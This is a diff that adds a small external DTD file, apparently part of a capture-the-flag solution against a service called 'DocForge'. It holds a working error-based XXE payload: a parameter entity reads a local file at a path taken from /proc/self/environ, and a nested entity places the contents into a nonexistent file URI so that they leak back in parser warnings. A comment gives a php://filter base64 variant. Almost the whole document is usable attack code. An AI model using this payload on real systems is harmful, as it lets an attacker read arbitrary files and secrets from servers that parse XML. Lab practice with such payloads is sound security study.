@@ -1,0 +1,10 @@
+<!-- Error-based read of the MULTI-LINE flag, once you know FLAG_PATH.
+     The file content (newlines and all) is placed into an unresolvable URI and
+     echoed back in DocForge's parser "warnings". Replace FLAG_PATH with the path
+     you recovered from /proc/self/environ.
+     (If the content has characters that break the URI, swap the first line for
+      the php://filter base64 form and decode the result, as in environ-error.dtd.) -->
+<!ENTITY % file SYSTEM "file://FLAG_PATH">
+<!ENTITY % eval "<!ENTITY &#x25; err SYSTEM 'file:///nonexistent/%file;'>">
+%eval;
+%err;
